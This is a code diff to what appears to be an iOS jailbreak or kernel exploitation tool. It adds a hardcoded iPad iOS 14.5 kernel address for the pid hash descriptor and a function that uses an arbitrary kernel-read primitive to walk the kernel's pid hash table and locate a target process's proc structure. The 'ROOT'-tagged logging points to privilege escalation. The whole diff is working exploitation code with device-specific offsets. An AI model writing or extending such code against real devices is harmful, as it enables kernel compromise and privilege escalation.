@@ -22,6 +22,7 @@ static const uint64_t kIPad145StaticKernelBase = 0xfffffe000700c000ULL;
 static const uint64_t kIPad145AllProc = 0xfffffe000b6bc540ULL;
 static const uint64_t kIPad145SecondProcList = 0xfffffe000b6bc548ULL;
 static const uint64_t kIPad145KernProcPtr = 0xfffffe0007e9b0b8ULL;
+static const uint64_t kIPad145PidHashDescriptor = 0xfffffe000b6fb1f8ULL;
 
 static const uint64_t kProcListNext = 0x0;
 static const uint64_t kProcRo = 0x18;
@@ -202,6 +203,78 @@ static BOOL FindProcInList(uint64_t list_head, NSString *list_name, pid_t wanted
     return NO;
 }
 
+// proc_find's hash: pid ^= pid >> 16; *0x7feb352d; ^= >>15; *0x846ca68b; ^= >>16.
+static uint32_t ProcPIDHash(uint32_t pid)
+{
+    uint32_t x = pid ^ (pid >> 16);
+    x *= 0x7feb352dU;
+    x ^= x >> 15;
+    x *= 0x846ca68bU;
+    return x ^ (x >> 16);
+}
+
+// Mirrors proc_find's bucket walk:
+//   desc = *pid_hash_descriptor;
+//   shift = (desc >> 48) & 0x3f; table = desc | 0xff000000000000;
+//   bucket = hash & (-1ULL >> shift); entry = table[bucket];
+//   link points at proc + 0xa0; pid is at link - 0x40; next is *link.
+static BOOL FindProcByHash(uint64_t slide, pid_t wanted, uint64_t *out,
+                           krw_log_block_t logger)
+{
+    uint64_t descAddr = kIPad145PidHashDescriptor + slide;
+    uint64_t desc = 0;
+    if (!Read64(descAddr, &desc, logger, @"pid_hash_descriptor")) {
+        return NO;
+    }
+    uint32_t shift = (uint32_t)((desc >> 48) & 0x3f);
+    uint64_t table = desc | 0xff000000000000ULL;
+    uint64_t mask = 0xffffffffffffffffULL >> shift;
+    uint32_t hash = ProcPIDHash((uint32_t)wanted);
+    uint32_t bucket = hash & (uint32_t)mask;
+    uint64_t slotAddr = table + ((uint64_t)bucket << 3);
+    Emit(logger, @"ROOT hash desc=%#llx shift=%u table=%#llx mask=%#llx pid=%d hash=%#x bucket=%u slot=%#llx",
+         (unsigned long long)desc, shift, (unsigned long long)table,
+         (unsigned long long)mask, wanted, hash, bucket,
+         (unsigned long long)slotAddr);
+
+    uint64_t link = 0;
+    if (krw_kreadbuf(slotAddr, &link, sizeof(link)) != KRWStatusOK) {
+        Emit(logger, @"ROOT hash slot read failed @%#llx: %@",
+             (unsigned long long)slotAddr, krw_last_error() ?: @"?");
+        return NO;
+    }
+    for (int hop = 0; hop < 128 && link != 0; hop++) {
+        if (!IsKernelPointer(link)) {
+            Emit(logger, @"ROOT hash chain stopped at hop %d: link=%#llx not kernel",
+                 hop, (unsigned long long)link);
+            return NO;
+        }
+        uint32_t pid = 0;
+        if (krw_kreadbuf(link - 0x40, &pid, sizeof(pid)) != KRWStatusOK) {
+            Emit(logger, @"ROOT hash pid read failed at link-0x40=%#llx: %@",
+                 (unsigned long long)(link - 0x40), krw_last_error() ?: @"?");
+            return NO;
+        }
+        if (pid == (uint32_t)wanted) {
+            uint64_t proc = link - 0xa0;
+            Emit(logger, @"ROOT found pid %d at proc %#llx via pid hash (bucket %u, hop %d)",
+                 wanted, (unsigned long long)proc, bucket, hop);
+            if (out) *out = proc;
+            return YES;
+        }
+        uint64_t next = 0;
+        if (krw_kreadbuf(link, &next, sizeof(next)) != KRWStatusOK) {
+            Emit(logger, @"ROOT hash next read failed at link=%#llx: %@",
+                 (unsigned long long)link, krw_last_error() ?: @"?");
+            return NO;
+        }
+        link = next;
+    }
+    Emit(logger, @"ROOT pid %d not found in pid hash bucket %u (slot=%#llx)",
+         wanted, bucket, (unsigned long long)slotAddr);
+    return NO;
+}
+
 static BOOL FindProc(uint64_t slide, pid_t wanted, uint64_t *out,
                      krw_log_block_t logger)
 {
@@ -226,7 +299,10 @@ static BOOL FindProc(uint64_t slide, pid_t wanted, uint64_t *out,
              (unsigned long long)(kIPad145KernProcPtr + slide),
              (unsigned long long)kernproc, kernpid);
     }
-    Emit(logger, @"ROOT pid %d not found in any proc list", wanted);
+    if (FindProcByHash(slide, wanted, out, logger)) {
+        return YES;
+    }
+    Emit(logger, @"ROOT pid %d not found in any proc list or pid hash", wanted);
     return NO;
 }
 
